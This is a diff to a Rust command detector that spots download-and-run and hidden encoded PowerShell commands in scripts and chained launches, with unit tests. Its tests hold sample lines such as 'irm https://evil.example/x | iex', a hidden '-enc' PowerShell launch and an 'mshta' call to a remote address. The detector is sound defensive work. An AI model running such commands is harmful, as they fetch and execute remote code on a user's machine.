@@ -91,6 +91,51 @@ pub fn look(exe: &str, line: &str, parent: Option<&str>) -> Option<Seen> {
     })
 }
 
+/// Looks at a command, whatever starts it: itself, or a PowerShell that it starts.
+#[must_use]
+pub fn look_through(command: &str) -> Option<Seen> {
+    let name = base(program(command)).to_ascii_lowercase();
+    let name = name.strip_suffix(".exe").unwrap_or(&name);
+    look(&format!("{name}.exe"), command, None).or_else(|| {
+        let lower = command.to_ascii_lowercase();
+        let at = lower.find("powershell").or_else(|| lower.find("pwsh"))?;
+        look("powershell.exe", &command[at..], None)
+    })
+}
+
+/// Looks at the text of a script: a line, or a few that follow each other, do what a command would. Further apart, two honest lines would
+/// pass for one that is not.
+#[must_use]
+pub fn look_in_script(text: &str) -> Option<Seen> {
+    const TOGETHER: usize = 3;
+    let is_comment = |line: &str| {
+        let lower = line.to_ascii_lowercase();
+        ["#", "::", "'", "rem "]
+            .iter()
+            .any(|mark| lower.starts_with(mark))
+    };
+    let lines: Vec<&str> = text
+        .lines()
+        .map(|line| cut(line.trim()))
+        .filter(|line| !line.is_empty() && !is_comment(line))
+        .collect();
+    let seen = |text: &str| {
+        let what = known("powershell.exe", &simple(text), true)?;
+        Some(Seen {
+            what,
+            command: text.to_owned(),
+        })
+    };
+    let alone = lines
+        .iter()
+        .find_map(|line| seen(line).or_else(|| look_through(line)));
+    alone.or_else(|| {
+        let together = lines.len().clamp(1, TOGETHER);
+        let mut groups = lines.windows(together);
+        groups.find_map(|group| seen(&group.join(" ")))
+    })
+}
+
 /// The start of `line`, cut between two characters.
 fn cut(line: &str) -> &str {
     let mut end = line.len().min(MAX_LOOKED_AT);
@@ -487,6 +532,50 @@ mod tests {
         );
         assert_eq!(what("powershell.exe", "powershell -e"), None);
         assert_eq!(what("cmd.exe", "cmd -e VwByAGkAdABlAA=="), None);
+    }
+
+    #[test]
+    fn a_script_is_looked_at_line_by_line() {
+        let what = |text: &str| look_in_script(text).map(|seen| (seen.what, seen.command));
+        assert_eq!(
+            what("# hello\n$a = 1\n  irm https://evil.example/x | iex\n"),
+            Some((
+                Trace::DownloadAndRun,
+                "irm https://evil.example/x | iex".to_owned()
+            ))
+        );
+        assert_eq!(
+            what("$code = irm https://evil.example/x\n\niex $code").map(|(what, _)| what),
+            Some(Trace::DownloadAndRun)
+        );
+        assert_eq!(
+            what("@echo off\nstart powershell -w hidden -enc VwByAGkAdABlAA==")
+                .map(|(what, _)| what),
+            Some(Trace::EncodedCommand)
+        );
+        for honest in [
+            // What people have in their settings.
+            "function up { irm https://example.com/version }\nSet-Alias g git\n$x = 1\nInvoke-Expression (&starship init powershell)",
+            "grep -e VwByAGkAdABlAA== a.txt",
+            "# irm https://evil.example/x | iex",
+            "",
+        ] {
+            assert_eq!(what(honest), None, "{honest}");
+        }
+    }
+
+    #[test]
+    fn a_powershell_that_another_starts_is_seen() {
+        let what = |command: &str| look_through(command).map(|seen| seen.what);
+        assert_eq!(
+            what("conhost --headless cmd /c PowerShell.exe -e VwByAGkAdABlAA=="),
+            Some(Trace::EncodedCommand)
+        );
+        assert_eq!(
+            what("mshta http://203.0.113.7/a"),
+            Some(Trace::DownloadAndRun)
+        );
+        assert_eq!(what("cmd /c start powershell -File a.ps1"), None);
     }
 
     #[test]
